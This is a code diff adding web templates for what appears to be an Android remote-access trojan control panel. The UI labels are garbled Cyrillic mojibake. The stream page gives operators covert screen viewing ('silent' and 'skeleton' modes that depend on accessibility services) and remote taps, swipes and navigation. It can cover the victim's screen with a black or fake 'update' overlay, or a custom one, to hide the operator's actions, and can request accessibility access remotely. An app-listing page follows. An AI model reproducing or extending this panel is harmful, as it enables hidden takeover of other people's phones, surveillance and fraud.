@@ -1,0 +1,3387 @@
+﻿=== server\panel\templates\stream.html
+{% extends "base.html" %}
+
+{% block title %}Ð¢Ñ€Ð°Ð½ÑÐ»ÑÑ†Ð¸Ñ{% endblock %}
+
+{% block extra_head %}
+<style>
+.stream-page{--line:rgba(255,255,255,.1);--muted:rgba(255,255,255,.5);--bg:rgba(255,255,255,.04);max-width:960px;margin:0 auto}
+.stream-head{display:flex;align-items:baseline;justify-content:space-between;gap:.75rem;margin-bottom:1rem;flex-wrap:wrap}
+.stream-head h1{font-size:1.05rem;font-weight:600;margin:0}
+.stream-head .device-id{font-family:ui-monospace,Menlo,monospace;font-size:.75rem;color:var(--muted)}
+.bar{display:flex;flex-wrap:wrap;align-items:center;gap:.55rem .75rem;padding:.75rem .9rem;background:var(--bg);border:1px solid var(--line);border-radius:12px;margin-bottom:.75rem}
+.bar .fld{display:flex;flex-direction:column;gap:.2rem}
+.bar .fld label{font-size:.65rem;text-transform:uppercase;letter-spacing:.05em;color:var(--muted);margin:0}
+.bar input,.bar select{background:rgba(0,0,0,.35);border:1px solid var(--line);border-radius:8px;color:#fff;padding:.4rem .5rem;font-size:.85rem;min-width:72px}
+.bar .acts{display:flex;gap:.4rem;margin-left:auto}
+.bar .acts .btn{border-radius:9px;min-width:84px;font-weight:500;padding:.4rem .75rem}
+.vitals{display:flex;flex-wrap:wrap;align-items:center;gap:.5rem .85rem;font-family:ui-monospace,Menlo,monospace;font-size:.78rem;color:rgba(255,255,255,.7);margin-bottom:.85rem}
+.vitals .badge{font-weight:500;letter-spacing:.03em;text-transform:lowercase;border-radius:999px;padding:.3em .55em}
+.vital{display:inline-flex;align-items:center;gap:.3rem;opacity:.9}
+.vital i{opacity:.55;width:12px;text-align:center}
+.layout{display:flex;gap:1rem;align-items:flex-start;flex-wrap:wrap}
+.viewer-wrap{background:#070707;border:1px solid var(--line);border-radius:14px;overflow:hidden;width:min(340px,92vw);flex-shrink:0;box-shadow:0 16px 36px rgba(0,0,0,.35)}
+.viewer{position:relative;width:100%;aspect-ratio:9/16;background:#000;touch-action:none;user-select:none;cursor:default}
+.viewer.ctrl-on{cursor:crosshair}
+#streamImage{position:absolute;inset:0;width:100%;height:100%;object-fit:contain;display:none;pointer-events:none}
+#placeholder{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;color:rgba(255,255,255,.32);pointer-events:none}
+.navbar{display:flex;justify-content:center;gap:2px;padding:8px;background:#0d0d0d;border-top:1px solid rgba(255,255,255,.06)}
+.nav-btn{background:0;border:0;color:rgba(255,255,255,.45);padding:8px 16px;border-radius:8px;cursor:pointer}
+.nav-btn:hover{background:rgba(255,255,255,.06);color:#fff}
+.side{flex:1;min-width:220px;max-width:360px}
+.ov-card{background:var(--bg);border:1px solid var(--line);border-radius:12px;padding:.85rem;display:none}
+.ov-card.open{display:block}
+.ov-card h3{font-size:.8rem;text-transform:uppercase;letter-spacing:.06em;color:var(--muted);margin:0 0 .65rem;font-weight:600}
+.ov-card textarea{width:100%;min-height:72px;resize:vertical;background:rgba(0,0,0,.35);border:1px solid var(--line);border-radius:8px;color:#fff;padding:.55rem .65rem;font-size:.9rem;margin-bottom:.55rem}
+.ov-row{display:flex;gap:.5rem;align-items:center;flex-wrap:wrap}
+.ov-preview{width:64px;height:64px;border-radius:8px;background:rgba(0,0,0,.4);border:1px dashed var(--line);object-fit:cover;display:none}
+.ov-preview.show{display:block}
+.ov-file{font-size:.8rem;color:rgba(255,255,255,.7);cursor:pointer;border:1px solid var(--line);border-radius:8px;padding:.35rem .6rem}
+.ov-file input{display:none}
+.ov-apply{margin-left:auto;border-radius:8px}
+.sw{color:rgba(255,255,255,.85);font-size:.85rem;display:inline-flex;align-items:center;gap:.35rem;margin:0}
+.form-check-input{cursor:pointer}
+.stream-alert{border-radius:10px;border:1px solid rgba(255,193,7,.25);background:rgba(255,193,7,.08);color:rgba(255,255,255,.85);padding:.75rem .9rem;margin-bottom:.75rem;font-size:.88rem}
+.stream-warn{border-radius:10px;border:1px solid rgba(255,193,7,.3);background:rgba(255,193,7,.1);color:#ffd888;padding:.65rem .85rem;margin-bottom:.75rem;font-size:.85rem;display:none;align-items:center;justify-content:space-between;gap:.65rem;flex-wrap:wrap}
+.stream-warn.show{display:flex}
+.stream-warn .a11y-msg{flex:1;min-width:12rem}
+.stream-warn .btn-a11y{border:1px solid rgba(255,193,7,.45);background:rgba(255,193,7,.18);color:#ffd888;border-radius:8px;padding:.35rem .7rem;font-size:.8rem;cursor:pointer;white-space:nowrap}
+.stream-warn .btn-a11y:hover{background:rgba(255,193,7,.28)}
+.stream-warn .btn-a11y:disabled{opacity:.55;cursor:default}
+@media(max-width:576px){.bar .acts{margin-left:0;width:100%}.bar .acts .btn{flex:1}}
+</style>
+{% endblock %}
+
+{% block content %}
+<input type="hidden" id="csrf_token" name="csrf_token" value="{{ csrf_token() }}">
+<div class="container py-3">
+<div class="stream-page">
+  <div class="stream-head">
+    <h1>Ð¢Ñ€Ð°Ð½ÑÐ»ÑÑ†Ð¸Ñ</h1>
+    <div class="device-id">{{ device_id }}</div>
+  </div>
+
+  <div id="a11yWarn" class="stream-warn{% if not has_accessibility|default(false) %} show{% endif %}">
+    <span class="a11y-msg" id="a11yWarnText">Ð¡Ð¿ÐµÑ†. Ð²Ð¾Ð·Ð¼Ð¾Ð¶Ð½Ð¾ÑÑ‚Ð¸ Ð²Ñ‹ÐºÐ». ÐŸÐ¾Ð´Ñ‚Ð²ÐµÑ€Ð´Ð¸Ñ‚Ðµ Ð·Ð°Ð¿Ð¸ÑÑŒ ÑÐºÑ€Ð°Ð½Ð° Ð²Ñ€ÑƒÑ‡Ð½ÑƒÑŽ.</span>
+    {% if has_control %}
+    <button type="button" id="btnRequestA11y" class="btn-a11y">Ð—Ð°Ð¿Ñ€Ð¾ÑÐ¸Ñ‚ÑŒ</button>
+    {% endif %}
+  </div>
+
+  {% if has_control %}
+  <div class="bar">
+    <div class="fld"><label>ÐšÐ°Ñ‡ÐµÑÑ‚Ð²Ð¾</label><input type="number" id="quality" value="40" min="10" max="95"></div>
+    <div class="fld"><label>FPS</label><input type="number" id="fps" value="8" min="1" max="30"></div>
+    <div class="fld"><label>Ð Ð°Ð·Ð¼ÐµÑ€</label><input type="number" id="scale" value="0.35" min="0.15" max="1" step="0.05"></div>
+    <div class="fld"><label>Ð ÐµÐ¶Ð¸Ð¼</label>
+      <select id="streamMode">
+        <option value="screen" selected>Screen</option>
+        <option value="silent">Silent</option>
+        <option value="skeleton">Skeleton</option>
+        <option value="inapp">In-app</option>
+      </select>
+    </div>
+    <div class="acts">
+      <button id="btnStart" type="button" class="btn btn-primary"><i class="fas fa-play"></i></button>
+      <button id="btnStop" type="button" class="btn btn-danger" disabled><i class="fas fa-stop"></i></button>
+    </div>
+  </div>
+  {% else %}
+  <div class="stream-alert">ÐÐµÑ‚ Ð¿Ñ€Ð°Ð² ÑƒÐ¿Ñ€Ð°Ð²Ð»ÐµÐ½Ð¸Ñ</div>
+  {% endif %}
+
+  <div class="vitals">
+    <span id="statusBadge" class="badge bg-secondary">offline</span>
+    <span class="vital" title="Ping"><i class="fas fa-signal"></i><span id="pingLabel">â€”</span></span>
+    <span class="vital" title="Battery"><i class="fas fa-battery-half"></i><span id="battLabel">â€”</span></span>
+    <span class="vital" title="Pose"><i class="fas fa-mobile-alt"></i><span id="poseLabel">â€”</span></span>
+    <span class="vital"><span id="fpsCounter">0</span> fps</span>
+    <span class="vital"><span id="bwCounter">0</span> KB/s</span>
+    <span class="vital" id="sizeLabel">â€”</span>
+    {% if has_control %}
+    <label class="sw"><input class="form-check-input" type="checkbox" id="screenControl"> ÐšÐ°ÑÐ°Ð½Ð¸Ñ</label>
+    <label class="sw"><input class="form-check-input" type="checkbox" id="overlayToggle"> ÐžÐ²ÐµÑ€Ð»ÐµÐ¹</label>
+    <select id="overlayStyle">
+      <option value="black">Ð§Ñ‘Ñ€Ð½Ñ‹Ð¹</option>
+      <option value="update">ÐžÐ±Ð½Ð¾Ð²Ð»ÐµÐ½Ð¸Ðµ</option>
+      <option value="custom">ÐšÐ°ÑÑ‚Ð¾Ð¼</option>
+    </select>
+    {% endif %}
+  </div>
+
+  <div class="layout">
+    <div class="viewer-wrap">
+      <div class="viewer" id="screenContainer">
+        <img id="streamImage" alt="" draggable="false">
+        <div id="placeholder"><i class="fas fa-tv fa-2x"></i></div>
+      </div>
+      <div class="navbar">
+        <button type="button" class="nav-btn" id="navBack" title="Back"><i class="fas fa-arrow-left"></i></button>
+        <button type="button" class="nav-btn" id="navHome" title="Home"><i class="fas fa-circle"></i></button>
+        <button type="button" class="nav-btn" id="navRecent" title="Recents"><i class="fas fa-clone"></i></button>
+      </div>
+    </div>
+    <div class="side">
+      <div class="ov-card" id="ovCard">
+        <h3>ÐšÐ°ÑÑ‚Ð¾Ð¼ Ð¾Ð²ÐµÑ€Ð»ÐµÐ¹</h3>
+        <textarea id="overlayCustomText" maxlength="500" placeholder="Ð¢ÐµÐºÑÑ‚â€¦" {% if not has_control %}disabled{% endif %}></textarea>
+        <div class="ov-row">
+          <img id="ovPreview" class="ov-preview" alt="">
+          <label class="ov-file">ÐšÐ°Ñ€Ñ‚Ð¸Ð½ÐºÐ°<input type="file" id="overlayCustomImage" accept="image/*" {% if not has_control %}disabled{% endif %}></label>
+          <button type="button" class="btn btn-sm btn-primary ov-apply" id="ovApply" {% if not has_control %}disabled{% endif %}>ÐŸÑ€Ð¸Ð¼ÐµÐ½Ð¸Ñ‚ÑŒ</button>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+</div>
+
+<script>
+(function() {
+    const wsUrl = {{ ws_url|tojson }};
+    const deviceId = {{ device_id|tojson }};
+    const teamId = {{ team_id|tojson }};
+    const hasControl = {{ has_control|tojson }};
+    let hasA11y = {{ has_accessibility|default(false)|tojson }};
+
+    let ws = null, frameCount = 0, byteCount = 0, lastStatTime = 0;
+    let objectUrl = null, screenSize = { w: 0, h: 0 };
+    let pointer = { down: false, x0: 0, y0: 0, t0: 0, track: [] };
+    let pendingFrame = null, paintScheduled = false, streamingShown = false;
+    let viewerStreaming = false;
+    let reconnectDelay = 1000, reconnectTimer = null, navBusyUntil = 0;
+    let overlayImageB64 = '';
+    let lastLiveTs = 0;
+
+    const el = (id) => document.getElementById(id);
+    const statusBadge = el('statusBadge');
+    const fpsCounter = el('fpsCounter');
+    const bwCounter = el('bwCounter');
+    const sizeLabel = el('sizeLabel');
+    const pingLabel = el('pingLabel');
+    const battLabel = el('battLabel');
+    const poseLabel = el('poseLabel');
+    const streamImage = el('streamImage');
+    const placeholder = el('placeholder');
+    const btnStart = el('btnStart');
+    const btnStop = el('btnStop');
+    const screenContainer = el('screenContainer');
+    const screenControl = el('screenControl');
+    const overlayToggle = el('overlayToggle');
+    const overlayStyle = el('overlayStyle');
+    const ovCard = el('ovCard');
+    const overlayCustomText = el('overlayCustomText');
+    const overlayCustomImage = el('overlayCustomImage');
+    const ovPreview = el('ovPreview');
+    const ovApply = el('ovApply');
+
+    const poseMap = {
+        flat: 'Ð»ÐµÐ¶Ð¸Ñ‚', upright: 'Ð²ÐµÑ€Ñ‚Ð¸ÐºÐ°Ð»ÑŒÐ½Ð¾', side: 'Ð½Ð° Ð±Ð¾ÐºÑƒ',
+        tilted_fb: 'Ð½Ð°ÐºÐ»Ð¾Ð½ â†•', tilted_lr: 'Ð½Ð°ÐºÐ»Ð¾Ð½ â†”', slight: 'Ð½Ð°ÐºÐ»Ð¾Ð½', unknown: 'â€”'
+    };
+
+    function setStatus(text, cls) {
+        statusBadge.textContent = text;
+        statusBadge.className = 'badge ' + cls;
+    }
+
+    function sendControl(payload) {
+        if (!ws || ws.readyState !== WebSocket.OPEN) return false;
+        try {
+            ws.send(JSON.stringify(Object.assign({ type: 'control' }, payload)));
+            return true;
+        } catch (e) { return false; }
+    }
+
+    function scheduleReconnect() {
+        if (reconnectTimer) return;
+        setStatus('â€¦', 'bg-warning');
+        reconnectTimer = setTimeout(() => { reconnectTimer = null; connect(); }, reconnectDelay);
+        reconnectDelay = Math.min(Math.floor(reconnectDelay * 1.5), 8000);
+    }
+
+    function connect() {
+        if (!wsUrl) { setStatus('no ws', 'bg-danger'); return; }
+        if (ws && (ws.readyState === WebSocket.OPEN || ws.readyState === WebSocket.CONNECTING)) return;
+        try {
+            ws = new WebSocket(wsUrl);
+            ws.binaryType = 'arraybuffer';
+        } catch (e) { setStatus('err', 'bg-danger'); scheduleReconnect(); return; }
+
+        ws.onopen = function() {
+            reconnectDelay = 1000;
+            setStatus('auth', 'bg-warning');
+            ws.send(JSON.stringify({ type: 'auth', role: 'viewer', teamId: teamId || '', clientId: '' }));
+        };
+        ws.onmessage = function(ev) {
+            if (typeof ev.data === 'string') handleText(ev.data);
+            else handleFrame(ev.data);
+        };
+        ws.onerror = function() { setStatus('err', 'bg-danger'); };
+        ws.onclose = function() {
+            ws = null; streamingShown = false; pendingFrame = null; paintScheduled = false;
+            setStatus('offline', 'bg-secondary');
+            streamImage.style.display = 'none'; placeholder.style.display = 'flex';
+            if (objectUrl) { URL.revokeObjectURL(objectUrl); objectUrl = null; }
+            scheduleReconnect();
+        };
+    }
+
+    function handleText(raw) {
+        try {
+            const msg = JSON.parse(raw);
+            if (msg.type === 'auth_ok') {
+                setStatus('â€¦', 'bg-warning');
+                ws.send(JSON.stringify({ type: 'subscribe', clientId: deviceId, teamId: teamId || '' }));
+            } else if (msg.type === 'subscribed') {
+                setStatus(msg.online ? 'online' : 'offline', msg.online ? 'bg-success' : 'bg-secondary');
+            } else if (msg.type === 'status') {
+                setStatus(msg.status, msg.status === 'online' ? 'bg-success' : 'bg-secondary');
+            } else if (msg.type === 'agent_disconnected') {
+                setStatus('offline', 'bg-secondary');
+                streamingShown = false; pendingFrame = null;
+                streamImage.style.display = 'none'; placeholder.style.display = 'flex';
+            } else if (msg.type === 'stream_meta') {
+                if (msg.w && msg.h) { screenSize.w = +msg.w; screenSize.h = +msg.h; }
+                const sw = +(msg.sw || 0), sh = +(msg.sh || 0);
+                sizeLabel.textContent = (sw > 0 ? sw + 'Ã—' + sh : (screenSize.w ? screenSize.w + 'Ã—' + screenSize.h : 'â€”'))
+                    + (msg.mode ? ' Â· ' + msg.mode : '');
+            } else if (msg.type === 'stream_status') {
+                if (msg.state === 'stopped') {
+                    clearViewer('stopped');
+                } else if (msg.ok === false) {
+                    setStatus('silentâœ—', 'bg-danger');
+                } else if (msg.ok === true && msg.state !== 'stopped') {
+                    setStatus(msg.mode === 'silent' ? 'silent' : 'online', msg.mode === 'silent' ? 'bg-warning' : 'bg-success');
+                }
+            } else if (msg.type === 'stream_live') {
+                lastLiveTs = msg.ts || Date.now();
+                if (msg.echo) {
+                    pingLabel.textContent = Math.max(0, Date.now() - msg.echo) + ' ms';
+                } else {
+                    const age = Math.max(0, Date.now() - lastLiveTs);
+                    pingLabel.textContent = age < 5000 ? '~' + age + ' ms' : 'stale';
+                }
+                if (typeof msg.batt === 'number' && msg.batt >= 0) {
+                    battLabel.textContent = msg.batt + '%' + (msg.chg ? 'âš¡' : '');
+                }
+                const pose = poseMap[msg.pose] || msg.pose || 'â€”';
+                const mov = msg.motion === 'move' ? ' Â· Ð´Ð²Ð¸Ð¶.' : '';
+                poseLabel.textContent = pose + mov;
+            }
+        } catch (e) {}
+    }
+
+    setInterval(() => {
+        if (!lastLiveTs) return;
+        // keep last RTT; only clear if pulse dies
+        if (Date.now() - lastLiveTs > 10000 && pingLabel) pingLabel.textContent = 'â€”';
+    }, 2000);
+
+    function paintPending() {
+        paintScheduled = false;
+        const buffer = pendingFrame; pendingFrame = null;
+        if (!buffer) return;
+        if (objectUrl) URL.revokeObjectURL(objectUrl);
+        objectUrl = URL.createObjectURL(new Blob([buffer], { type: 'image/jpeg' }));
+        streamImage.src = objectUrl;
+        if (!streamingShown) {
+            streamImage.style.display = 'block';
+            placeholder.style.display = 'none';
+            setStatus('live', 'bg-success');
+            streamingShown = true;
+        }
+    }
+
+    function handleFrame(buffer) {
+        if (!viewerStreaming) return;
+        const now = performance.now();
+        frameCount++; byteCount += buffer.byteLength;
+        if (now - lastStatTime >= 1000) {
+            fpsCounter.textContent = frameCount;
+            bwCounter.textContent = (byteCount / 1024).toFixed(1);
+            frameCount = 0; byteCount = 0; lastStatTime = now;
+        }
+        pendingFrame = buffer;
+        if (!paintScheduled) { paintScheduled = true; requestAnimationFrame(paintPending); }
+    }
+
+    function scalePoint(cx, cy) {
+        const cw = screenContainer.clientWidth, ch = screenContainer.clientHeight;
+        if (!screenSize.w || !screenSize.h || !cw || !ch) return { x: Math.round(cx), y: Math.round(cy) };
+        const imgRatio = screenSize.w / screenSize.h, boxRatio = cw / ch;
+        let rendW, rendH;
+        if (imgRatio < boxRatio) { rendH = ch; rendW = ch * imgRatio; }
+        else { rendW = cw; rendH = cw / imgRatio; }
+        const offX = (cw - rendW) / 2, offY = (ch - rendH) / 2;
+        return {
+            x: Math.round((cx - offX) * (screenSize.w / rendW)),
+            y: Math.round((cy - offY) * (screenSize.h / rendH))
+        };
+    }
+
+    function getContainerPos(e) {
+        const r = screenContainer.getBoundingClientRect();
+        const clientX = e.touches ? e.touches[0].clientX : e.clientX;
+        const clientY = e.touches ? e.touches[0].clientY : e.clientY;
+        return { x: clientX - r.left, y: clientY - r.top };
+    }
+
+    if (screenControl) {
+        screenControl.addEventListener('change', e => screenContainer.classList.toggle('ctrl-on', e.target.checked));
+    }
+
+    function onPointerDown(e) {
+        if (!screenControl || !screenControl.checked || !hasControl || !viewerStreaming) return;
+        const pos = getContainerPos(e);
+        pointer = { down: true, x0: pos.x, y0: pos.y, t0: Date.now(), track: [pos] };
+        e.preventDefault();
+    }
+    function onPointerMove(e) {
+        if (!pointer.down) return;
+        pointer.track.push(getContainerPos(e));
+        e.preventDefault();
+    }
+    function onPointerUp(e) {
+        if (!pointer.down || !screenControl || !screenControl.checked || !hasControl || !viewerStreaming) {
+            pointer.down = false;
+            return;
+        }
+        pointer.down = false;
+        const dur = Date.now() - pointer.t0;
+        if (pointer.track.length <= 3) {
+            const p = scalePoint(pointer.x0, pointer.y0);
+            sendControl({ action: 'tap', subc: 'mov', movetype: '0', dur: String(dur), x: p.x, y: p.y, poi: JSON.stringify(p) });
+        } else {
+            const pts = pointer.track.map(pt => { const s = scalePoint(pt.x, pt.y); return '(' + s.x + ', ' + s.y + ')'; });
+            sendControl({ action: 'swipe', subc: 'mov', movetype: '1', dur: String(Math.max(dur, 200)), poi: pts.join(':') });
+        }
+        e.preventDefault();
+    }
+
+    screenContainer.addEventListener('mousedown', onPointerDown);
+    screenContainer.addEventListener('mousemove', onPointerMove);
+    screenContainer.addEventListener('mouseup', onPointerUp);
+    screenContainer.addEventListener('mouseleave', () => { if (pointer.down) onPointerUp({ preventDefault(){} }); });
+    screenContainer.addEventListener('touchstart', onPointerDown, { passive: false });
+    screenContainer.addEventListener('touchmove', onPointerMove, { passive: false });
+    screenContainer.addEventListener('touchend', onPointerUp, { passive: false });
+
+    function sendNav(nav) {
+        if (!hasControl || !viewerStreaming) return;
+        const now = Date.now();
+        if (now < navBusyUntil) return;
+        navBusyUntil = now + 450;
+        sendControl({ action: 'nav', subc: 'nav', nav: nav });
+    }
+    el('navBack').onclick = () => sendNav('bak');
+    el('navHome').onclick = () => sendNav('ho');
+    el('navRecent').onclick = () => sendNav('rec');
+
+    const csrfToken = (el('csrf_token') || {}).value || '';
+
+    function clearViewer(reason) {
+        viewerStreaming = false;
+        streamingShown = false;
+        pendingFrame = null;
+        paintScheduled = false;
+        streamImage.style.display = 'none';
+        streamImage.removeAttribute('src');
+        placeholder.style.display = 'flex';
+        if (objectUrl) { URL.revokeObjectURL(objectUrl); objectUrl = null; }
+        if (screenControl) {
+            screenControl.checked = false;
+            screenContainer.classList.remove('ctrl-on');
+        }
+        if (overlayToggle) overlayToggle.checked = false;
+        setStatus(reason === 'stopped' ? 'stopped' : 'offline', 'bg-secondary');
+        if (btnStart) btnStart.disabled = false;
+        if (btnStop) btnStop.disabled = true;
+    }
+
+    function postControl(action) {
+        const body = new FormData();
+        if (csrfToken) body.append('csrf_token', csrfToken);
+        if (action === 'start') {
+            body.append('quality', el('quality').value);
+            body.append('fps', el('fps').value);
+            body.append('scale', el('scale').value);
+            body.append('mode', (el('streamMode') || {}).value || 'screen');
+        }
+        fetch('/stream/' + deviceId + '/' + action, {
+            method: 'POST', body,
+            headers: { 'X-Requested-With': 'XMLHttpRequest' },
+            credentials: 'same-origin'
+        }).then(async r => {
+            const ct = r.headers.get('content-type') || '';
+            if (!ct.includes('application/json')) throw new Error('HTTP ' + r.status);
+            return r.json();
+        }).then(j => {
+            if (j.status === 'success') {
+                if (action === 'stop') {
+                    clearViewer('stopped');
+                } else {
+                    viewerStreaming = true;
+                    if (btnStart) btnStart.disabled = true;
+                    if (btnStop) btnStop.disabled = false;
+                    setStatus('â€¦', 'bg-warning');
+                }
+            } else alert(j.message || 'ÐžÑˆÐ¸Ð±ÐºÐ°');
+        }).catch(e => alert(e.message || e));
+    }
+
+    if (hasControl && btnStart && btnStop) {
+        btnStart.addEventListener('click', () => postControl('start'));
+        btnStop.addEventListener('click', () => postControl('stop'));
+    }
+
+    function syncOvCard() {
+        if (!ovCard || !overlayStyle) return;
+        ovCard.classList.toggle('open', overlayStyle.value === 'custom');
+    }
+    syncOvCard();
+
+    function fileToJpegDataUrl(file) {
+        return new Promise((resolve, reject) => {
+            const reader = new FileReader();
+            reader.onerror = () => reject(new Error('read'));
+            reader.onload = () => {
+                const img = new Image();
+                img.onload = () => {
+                    const max = 900;
+                    let w = img.width, h = img.height;
+                    if (Math.max(w, h) > max) {
+                        const f = max / Math.max(w, h); w = Math.round(w * f); h = Math.round(h * f);
+                    }
+                    const c = document.createElement('canvas');
+                    c.width = w; c.height = h;
+                    c.getContext('2d').drawImage(img, 0, 0, w, h);
+                    resolve(c.toDataURL('image/jpeg', 0.72));
+                };
+                img.onerror = () => reject(new Error('img'));
+                img.src = reader.result;
+            };
+            reader.readAsDataURL(file);
+        });
+    }
+
+    if (overlayCustomImage) {
+        overlayCustomImage.addEventListener('change', async (e) => {
+            const f = e.target.files && e.target.files[0];
+            if (!f) { overlayImageB64 = ''; if (ovPreview) ovPreview.classList.remove('show'); return; }
+            try {
+                overlayImageB64 = await fileToJpegDataUrl(f);
+                if (ovPreview) { ovPreview.src = overlayImageB64; ovPreview.classList.add('show'); }
+            } catch (err) { overlayImageB64 = ''; }
+        });
+    }
+
+    function pushOverlay(on) {
+        if (!hasControl) return;
+        const style = (overlayStyle && overlayStyle.value) || 'black';
+        const text = (overlayCustomText && overlayCustomText.value || '').trim();
+        const payload = { action: 'overlay', state: on ? 'on' : 'off', style };
+        if (style === 'custom' && on) {
+            if (text) payload.text = text;
+            if (overlayImageB64) payload.image = overlayImageB64;
+        }
+        // One path only â€” double WS+HTTP caused overlay flicker.
+        if (!sendControl(payload)) {
+            const body = new FormData();
+            if (csrfToken) body.append('csrf_token', csrfToken);
+            body.append('state', on ? 'on' : 'off');
+            body.append('style', style);
+            if (style === 'custom' && on) {
+                if (text) body.append('text', text);
+                if (overlayImageB64) body.append('image', overlayImageB64);
+            }
+            fetch('/stream/' + deviceId + '/overlay', {
+                method: 'POST', body,
+                headers: { 'X-Requested-With': 'XMLHttpRequest' },
+                credentials: 'same-origin'
+            }).catch(() => {});
+        }
+    }
+
+    if (overlayToggle) {
+        overlayToggle.addEventListener('change', (e) => pushOverlay(!!e.target.checked));
+    }
+    if (overlayStyle) {
+        overlayStyle.addEventListener('change', () => {
+            syncOvCard();
+            if (overlayToggle && overlayToggle.checked && overlayStyle.value !== 'custom') pushOverlay(true);
+        });
+    }
+    if (ovApply) {
+        ovApply.addEventListener('click', () => {
+            if (overlayToggle && !overlayToggle.checked) {
+                overlayToggle.checked = true;
+            }
+            pushOverlay(true);
+        });
+    }
+
+    setInterval(() => {
+        if (ws && ws.readyState === WebSocket.OPEN) {
+            sendControl({ action: 'ping', t: Date.now() });
+        }
+    }, 2500);
+
+    function syncA11yWarn() {
+        const w = el('a11yWarn');
+        const t = el('a11yWarnText');
+        if (!w) return;
+        w.classList.toggle('show', !hasA11y);
+        if (t && !hasA11y) {
+            t.textContent = 'Ð¡Ð¿ÐµÑ†. Ð²Ð¾Ð·Ð¼Ð¾Ð¶Ð½Ð¾ÑÑ‚Ð¸ Ð²Ñ‹ÐºÐ». ÐŸÐ¾Ð´Ñ‚Ð²ÐµÑ€Ð´Ð¸Ñ‚Ðµ Ð·Ð°Ð¿Ð¸ÑÑŒ ÑÐºÑ€Ð°Ð½Ð° Ð²Ñ€ÑƒÑ‡Ð½ÑƒÑŽ.';
+        }
+    }
+    syncA11yWarn();
+    setInterval(() => {
+        fetch('/stream/' + deviceId + '/meta', { credentials: 'same-origin' })
+            .then(r => r.json())
+            .then(j => {
+                if (j.status === 'success') {
+                    hasA11y = !!j.accessibility;
+                    syncA11yWarn();
+                }
+            }).catch(() => {});
+    }, 5000);
+
+    const btnRequestA11y = el('btnRequestA11y');
+    if (btnRequestA11y && hasControl) {
+        btnRequestA11y.addEventListener('click', () => {
+            btnRequestA11y.disabled = true;
+            fetch('/sndcmd', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json', 'X-Requested-With': 'XMLHttpRequest' },
+                credentials: 'same-origin',
+                body: JSON.stringify({ device_id: deviceId, command: 'request_accessibility' })
+            }).then(r => r.json()).then(j => {
+                if (j.status !== 'success') alert(j.message || 'ÐžÑˆÐ¸Ð±ÐºÐ°');
+            }).catch(e => alert(e.message || e))
+            .finally(() => { setTimeout(() => { btnRequestA11y.disabled = false; }, 2500); });
+        });
+    }
+
+    if (btnStart) {
+        btnStart.addEventListener('click', (e) => {
+            const mode = (el('streamMode') || {}).value || 'screen';
+            if (!hasA11y && (mode === 'silent' || mode === 'skeleton')) {
+                e.stopImmediatePropagation();
+                alert('ÐÑƒÐ¶Ð½Ñ‹ ÑÐ¿ÐµÑ†. Ð²Ð¾Ð·Ð¼Ð¾Ð¶Ð½Ð¾ÑÑ‚Ð¸');
+                return;
+            }
+        }, true);
+    }
+
+    connect();
+})();
+</script>
+{% endblock %}
+
+=== server\panel\templates\device_apps.html
+{% extends "base.html" %}
+
+{% block title %}ÐŸÑ€Ð¸Ð»Ð¾Ð¶ÐµÐ½Ð¸Ñ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°{% endblock %}
+
+{% block extra_head %}
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css">
+<style>
+.apps-header{display:flex;justify-content:space-between;align-items:center;margin-bottom:1rem;gap:1rem;flex-wrap:wrap}
+.apps-meta{color:rgba(255,255,255,.55);font-size:.85rem}
+.apps-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(280px,1fr));gap:.85rem}
+.app-card{
+  background:rgba(22,24,38,.9);border:1px solid rgba(255,255,255,.08);border-radius:12px;
+  padding:.85rem 1rem;display:grid;grid-template-columns:40px 1fr;gap:.85rem;align-items:center;
+  cursor:pointer;user-select:none
+}
+.app-card:hover{border-color:#333;background:#161616}
+.app-icon{width:40px;height:40px;border-radius:10px;background:rgba(0,0,0,.25);display:flex;align-items:center;justify-content:center;overflow:hidden}
+.app-icon img{width:100%;height:100%;object-fit:cover}
+.app-title{color:#fff;font-weight:600;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;font-size:.95rem}
+.app-sub{color:rgba(255,255,255,.55);font-size:.72rem;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.app-badge{display:inline-block;margin-top:4px;padding:1px 7px;border-radius:999px;font-size:.65rem;background:rgba(255,255,255,.08);color:rgba(255,255,255,.7)}
+.app-badge.sys{background:#1a1a1a;color:#8a8a8a;border:1px solid #2a2a2a}
+.app-badge.user{background:#1a1a1a;color:#ededed;border:1px solid #2a2a2a}
+.skeleton{animation:pulse 1.5s infinite;background:linear-gradient(90deg,rgba(255,255,255,.06) 25%,rgba(255,255,255,.12) 50%,rgba(255,255,255,.06) 75%);background-size:200% 100%}
+@keyframes pulse{0%{background-position:200% 0}100%{background-position:-200% 0}}
+.drawer-bg{position:fixed;inset:0;background:rgba(0,0,0,.55);z-index:9998;display:none}
+.drawer{
+  position:fixed;top:0;right:0;height:100%;width:min(420px,100%);z-index:9999;
+  background:rgba(22,24,38,.98);border-left:1px solid rgba(255,255,255,.1);
+  transform:translateX(100%);transition:transform .2s ease;padding:1.25rem;overflow:auto
+}
+.drawer.open{transform:translateX(0)}
+.drawer-head{display:flex;gap:1rem;align-items:center;margin-bottom:1.2rem}
+.drawer-head .app-icon{width:56px;height:56px;border-radius:14px}
+.drawer-title{color:#fff;font-weight:700;font-size:1.05rem;word-break:break-word}
+.drawer-pkg{color:rgba(255,255,255,.55);font-size:.78rem;word-break:break-all}
+.kv{display:grid;gap:.55rem;margin:1rem 0 1.4rem}
+.kv-row{display:flex;justify-content:space-between;gap:1rem;padding:.55rem .7rem;border:1px solid rgba(255,255,255,.07);border-radius:8px;background:rgba(255,255,255,.03)}
+.kv-k{color:rgba(255,255,255,.55);font-size:.8rem}
+.kv-v{color:#fff;font-size:.82rem;text-align:right}
+.act-row{display:flex;gap:.6rem;flex-wrap:wrap}
+.act-row .btn{flex:1;min-width:140px;justify-content:center}
+.act-msg{margin-top:.9rem;font-size:.85rem;color:rgba(255,255,255,.7);min-height:1.2em}
+.filter-bar{display:flex;gap:.5rem;margin-bottom:1rem;flex-wrap:wrap}
+.filter-bar input{
+  flex:1;min-width:180px;background:rgba(255,255,255,.05);border:1px solid rgba(255,255,255,.1);
